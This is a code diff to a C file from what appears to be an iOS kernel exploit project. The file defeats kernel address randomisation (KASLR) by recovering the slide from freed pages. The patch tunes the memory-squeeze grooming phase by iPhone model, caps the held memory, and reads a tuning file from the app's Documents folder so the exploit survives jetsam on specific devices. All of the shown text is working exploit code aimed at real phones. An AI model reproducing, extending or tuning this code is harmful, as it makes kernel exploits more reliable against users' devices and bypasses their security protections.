@@ -1,3 +1,8 @@
+// Part of Terminus, https://github.com/Revealer-team/Terminus
+// Copyright (C) 2026 Terminus contributors. License: GPL-3.0.
+// Modified for Cyanide since 2026-12-26. See PROVENANCE.txt and
+// LICENSE-Terminus-GPL-3.0.txt in Cyanide/terminus.
+
 /* Freed-page KASLR resolver by @ecc521 (https://x.com/ecc521).
  *
  * kaslr_slide: recover the kernel's KASLR slide from the pages the trigger
@@ -485,6 +490,16 @@ static double kstack_park(int n)
  * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
 #define SQ_CHUNK (16u << 20)
 #define SQ_APP_MARGIN (384ull << 20)
+/* Default headroom; raised per-device in squeeze() for targets that jetsam
+ * early (e.g. iPhone16,1). */
+static size_t sq_app_margin = SQ_APP_MARGIN;
+/* Some 8 GiB phones are jetsammed when the hold fills the whole app budget
+ * (~6.5 GiB there), before the scan pays off. They hold a bounded share
+ * instead: Terminus PR #34 (iPhone18,3) and #36 / Cyanide PR #10 (iPhone17,1),
+ * run by their authors on the phones. 0 = no cap, fill to the margin. */
+#define SQ_CAPPED_HOLD (2ull << 30)
+#define SQ_CAPPED_MARGIN (640ull << 20)
+static size_t sq_hold_max;
 static void **sq;
 static volatile int sq_n;
 static int sq_cap;
@@ -498,6 +513,22 @@ static pthread_mutex_t sq_lock = PTHREAD_MUTEX_INITIALIZER;
 static void *sustain_thread(void *v)
 {
 	(void)v;
+	/* With a capped hold, touch a few chunks per pass: walking all of it
+	 * every 50 ms starves the compressor it is supposed to keep busy. */
+	size_t cursor = 0;
+	while (sq_hold_max && !sustain_stop) {
+		pthread_mutex_lock(&sq_lock);
+		int chunks = sq_n;
+		for (int done = 0; done < 4 && chunks > 0; done++) {
+			volatile uint64_t *q = sq[cursor++ % (size_t)chunks];
+			uint64_t acc = 0;
+			for (size_t j = 0; j < SQ_CHUNK / 8; j += KPAGE / 8)
+				acc += q[j];
+			(void)acc;
+		}
+		pthread_mutex_unlock(&sq_lock);
+		usleep(20 * 1000);
+	}
 	while (!sustain_stop) {
 		for (int i = 0; i < sq_n && !sustain_stop; i++) {
 			pthread_mutex_lock(&sq_lock);
@@ -526,17 +557,58 @@ static void sq_fill(uint64_t *p, uint64_t x)
 		memcpy(p + o, p, 1u << 20);
 }
 
+/* The cap for this phone. A file named kslide_hold_mb in the app's Documents
+ * folder overrides it (256..4096), to retune a capped phone without a rebuild:
+ * iPhone17,1 on 24A437 needed 4096 (Terminus PR #46). */
+static size_t capped_hold(void)
+{
+	size_t cap = SQ_CAPPED_HOLD;
+	const char *home = getenv("HOME");
+	if (home && *home) {
+		char knob[1024];
+		snprintf(knob, sizeof knob, "%s/Documents/kslide_hold_mb", home);
+		FILE *f = fopen(knob, "r");
+		if (f) {
+			unsigned long mb = 0;
+			if (fscanf(f, "%lu", &mb) == 1 && mb >= 256 && mb <= 4096)
+				cap = (size_t)mb << 20;
+			fclose(f);
+		}
+	}
+	return cap;
+}
+
 /* Returns the MB held. */
 static size_t squeeze(void)
 {
 	size_t avail = os_proc_available_memory();
 	if (!avail)
 		return 0;
+	/* iPhone16,1 (15 Pro) was jetsammed near 5.4 GiB resident during the
+	 * initial fill (Terminus PR #33); keep more headroom on it. iPhone17,2
+	 * has the RAM and kernel layout of iPhone17,1 but no test report. Other
+	 * targets keep the 384 MiB default. */
+	char machine[32] = {0};
+	size_t mlen = sizeof machine;
+	sq_app_margin = SQ_APP_MARGIN;
+	sq_hold_max = 0;
+	if (sysctlbyname("hw.machine", machine, &mlen, NULL, 0) == 0) {
+		if (strcmp(machine, "iPhone16,1") == 0) {
+			sq_app_margin = 1536ull << 20;
+		} else if (strcmp(machine, "iPhone17,1") == 0 ||
+			   strcmp(machine, "iPhone17,2") == 0 ||
+			   strcmp(machine, "iPhone18,3") == 0) {
+			sq_app_margin = SQ_CAPPED_MARGIN;
+			sq_hold_max = capped_hold();
+		}
+	}
 	sq_cap = (int)(avail / SQ_CHUNK) + 1;
+	if (sq_hold_max && sq_cap > (int)(sq_hold_max / SQ_CHUNK))
+		sq_cap = (int)(sq_hold_max / SQ_CHUNK);
 	if (!(sq = calloc((size_t)sq_cap, sizeof *sq)))
 		return 0;
 	uint64_t x = 0x243F6A8885A308D3ull ^ (uint64_t)getpid();
-	while (sq_n < sq_cap && os_proc_available_memory() > SQ_APP_MARGIN + SQ_CHUNK) {
+	while (sq_n < sq_cap && os_proc_available_memory() > sq_app_margin + SQ_CHUNK) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p == MAP_FAILED)
@@ -546,6 +618,10 @@ static size_t squeeze(void)
 	}
 	sustain_stop = 0;
 	sustain_live = !pthread_create(&sustain_tid, NULL, sustain_thread, NULL);
+	if (sq_hold_max)
+		printf("[*] hold: %zu MB, capped at %zu MB (%zu MB still available)\n",
+		       (size_t)sq_n * (SQ_CHUNK >> 20), sq_hold_max >> 20,
+		       os_proc_available_memory() >> 20);
 	return (size_t)sq_n * (SQ_CHUNK >> 20);
 }
 
@@ -557,12 +633,12 @@ static void squeeze_hold(void)
 	if (!sq)
 		return;
 	size_t avail = os_proc_available_memory();
-	if (avail < SQ_APP_MARGIN / 2 && sq_n > 0) {
+	if (avail < sq_app_margin / 2 && sq_n > 0) {
 		pthread_mutex_lock(&sq_lock);
 		munmap(sq[--sq_n], SQ_CHUNK);
 		sq[sq_n] = NULL;
 		pthread_mutex_unlock(&sq_lock);
-	} else if (avail > SQ_APP_MARGIN + SQ_CHUNK && sq_n < sq_cap) {
+	} else if (avail > sq_app_margin + SQ_CHUNK && sq_n < sq_cap) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p != MAP_FAILED) {
